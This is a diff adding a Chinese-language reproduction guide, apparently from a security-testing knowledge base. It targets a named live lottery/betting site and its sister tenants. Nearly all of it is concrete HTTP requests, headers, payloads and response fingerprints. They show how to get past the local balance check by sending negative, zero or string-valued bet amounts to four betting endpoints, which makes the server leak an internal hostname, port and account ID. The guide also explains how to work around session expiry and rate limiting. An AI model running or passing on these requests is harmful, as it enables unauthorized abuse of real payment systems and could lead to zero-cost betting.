@@ -1,0 +1,81 @@
+# s198.pw /lgw 下注四写面 betCartAmountSum 负/零额绕过本地余额门
+（TCG LGS 同系第三租户实例；判据与 kb#784 852win、kb#684 78hk 完全同构，本条新增第四写面 single_picked/betting）
+
+## 前置（缺一不可）
+- 自有普通会员账号（**不要用他人账号**），登录名形如 0000033，口令 <REDACTED>；账号余额=0 是触发「本地余额门」语义的前置
+- 登录：POST /wps/session/login
+  Header: Merchant: <merchant 租户码，取自前端 JS 硬编码> / Device: web / Language: zh-CN / Content-Type: application/json
+  Header: Encryption: <用站点自身 encrypt.js 的 {RSA,DES} 方案生成的信封>
+  body: {"username":"<user>","password":"<pass>","geetestChallenge":"...","geetestSeccode":"...|jordan"}
+  → 200，value.token 为裸 UUID（36 位）。**Authorization 放裸 token，不加 Bearer**
+- /lgw 与 /wps 共用该 token（本部署无需 /lgw/sessions 桥接）
+- 传输：curl --noproxy '*' -4 -k 直连，串行间隔 ≥4.5s（Cloudflare 前置，HTTP/2）
+
+## 0. 现取实时期号（禁抄历史值）
+GET /lotto/lgw/games/opened/numero?prizeMode=Elott
+Authorization: <裸 token>   Merchant: <merchant>   Device: web
+→ 200/53573B，数组内取 {"gameId":307,"gameCode":"TXFFC","numero":"<实时值>","isSale":true}
+（约 25 期/小时轮换；用过期期号会落封盘错误，看不到余额门语义）
+
+## 0'. 落基线（三口径 + 流水）
+GET /wps/v2/wallets/balance                → 200/332B  sha256 前16=658b20e408d4780b
+                                             mainWalletBalance=0 / sumBalance=0 / sumCurrentBalance=0 / SAFE_BOX accountId=<acctId>
+GET /lotto/lgw/accounts/?prizeMode=Elott   → 200/69B   {"activeFlag":1,"balance":0,"availBalance":0}
+GET /lotto/lgw/orders/today                → 200/33B   {"orders":null,"orderSumTO":null}   md5前12=671ceeb1b04e
+GET /wps/relay/ODSFE2_MemTransDet?subordinateName=<登录名>&accountTypeId=9&excludeTxTypeIds=9203
+                                           → 200/73B   {"value":{"list":[],"total":0}}   sha 前16=e2bb231c64b43ae8
+（流水窗 ≤24 天；30 天纯毫秒窗会被 #1225 date_interval_30days 拒）
+
+## A. 正控：betCartAmountSum>0 时本地余额门如实拦截
+POST /lotto/lgw/orders/betting?rqts=<毫秒>
+Authorization: <裸 token>   Merchant: <merchant>   Device: web   Content-Type: application/json
+{"gameId":307,"currentNumero":"<实时期号>","winningStop":false,"abandoning":false,
+ "betCartAmountSum":2,"chase":false,"device":"WEB","orderType":1,"quickChase":false,
+ "prizeModeId":3,"bettingSlipString":"5~1~1805~1~0~1~~2"}
+→ HTTP 500 / 106B / md5前12=331e071a9671
+  {"success":false,"errorCode":"ACS_AVAILABLE_BALANCE_NOT_ENOUGH","message":"Available balance not enough."}
+判读：slip 已解析通过，请求卡在**本地** ACS 余额门。
+
+## B. 绕过：同一 body 只改金额（单变量配对差分）
+- betCartAmountSum=-1     → HTTP 500 / 222B / md5前12=399a54b9422b
+- betCartAmountSum=0      （重登后、新期号）→ 222B，**逐字节同 md5**
+- betCartAmountSum="-1"   （字符串形态）      → 222B，**逐字节同 md5**
+  {"success":false,"errorCode":"UNKNOWN_ERROR",
+   "message":"POST http://TCG-ACSV2-01:7001/ac-service-service/resources/transactions/bookTransactions_advanced/<acctId> returned a response status of 500 Internal Server Error"}
+判读：errorCode 由 ACS_AVAILABLE_BALANCE_NOT_ENOUGH 翻成 UNKNOWN_ERROR，且 message 逐字回显**内网主机名 TCG-ACSV2-01 / 端口 7001 / 内部 service 路径 / 本人真实资金 accountId** ⇒ 本地余额门未执行，请求直发内部记账微服务。数值/零值/字符串三形态同构。
+
+## C. 横向写面：同一缺陷覆盖四支
+| 端点 | body 形态 | sum=2 | sum=-1 |
+|---|---|---|---|
+| /lotto/lgw/orders/betting | 单对象 | 500/106B 331e071a9671 | 500/222B 399a54b9422b + 内网 URI |
+| /lotto/lgw/orders/betting/batch | 数组 | 500/106B 同上 | 500/222B 同上 |
+| /lotto/lgw/orders/betting/two_side | 数组 | 500/106B 同上 | 500/222B 同上 |
+| /lotto/lgw/orders/single_picked/betting | 单对象 | —（未做正控） | 500/222B 399a54b9422b + 同一内网 URI |
+- batch / two_side 必须发**数组体**，发单对象落参数绑定错误（不是绕过）
+- two_side 按数组元素 betCartAmountSum **累加净额**判定：net>0 拦、net≤0 放行，与元素顺序无关
+- 判据自闭合：正控恒 106B/331e071a9671，绕过恒 222B/399a54b9422b，两个固定 md5 分叉
+
+## D. 必做：证明未记账（写前 = 写后）
+重登后逐项回读 0'. 的四个口径：全部与基线**逐字节相同**，且所有写响应与读面均无
+orderDetailId / orderNo / orderMasterId / betOrderId / transactionId
+⇒ 下游 ACS 对 amount≤0 返回 500，未落记账。**只主张校验绕过 + 信息泄露，不主张资金损失。**
+
+## E. 会话行为（重要，否则会误判）
+/lgw 侧连续两次写请求后会话即失效：紧接第二发落 HTTP/2 **401 / content-length: 0 / 无 body / 无 x-error-code**。
+现场重登后同 payload 立刻恢复 500/222B 业务语义 ⇒ **"401/0B 不等于接口关闭"**，每档都要重登后再判。
+
+## 判据与定级
+- 成立：本地可用余额门只对 betCartAmountSum>0 生效（校验绕过）+ 未捕获下游异常回显内网主机/端口/内部路径/真实资金账户 ID（信息泄露）⇒ medium
+- 唯一升级抓手：若 ACS 侧改为受理 amount≤0，该形态立刻变成零成本/负成本下注通道
+- 跨租户：852win kb#784（三写面）、78hk kb#684 逐点同构 ⇒ 同代码多租户系统性缺陷
+
+## 证伪条件
+任一档（-1 / 0 / "-1"）也返回 ACS_AVAILABLE_BALANCE_NOT_ENOUGH，或出现 orderMasterId / 订单记录 / 余额与流水非零变动 ⇒ 判定不成立。
+
+## 失败时的常见原因
+1) Authorization 带 Bearer → 会话不认（本族放裸 token）
+2) 期号过期 / isSale=false → 落封盘错误，先 GET .../games/opened/numero?prizeMode=Elott 取实时值
+3) 把 HTTP 500 当失败 → 本族用 500 + errorCode 表达业务语义，判据是 errorCode 翻转 + 回显内网 URL
+4) 不做写前写后回读 → 会把校验绕过错报成资金损失
+5) 本域错误码是字符串 errorCode，不是 #NNN 数字码
+6) 漏做重登 → 把 401/0B 的会话失效误读成"接口关闭"
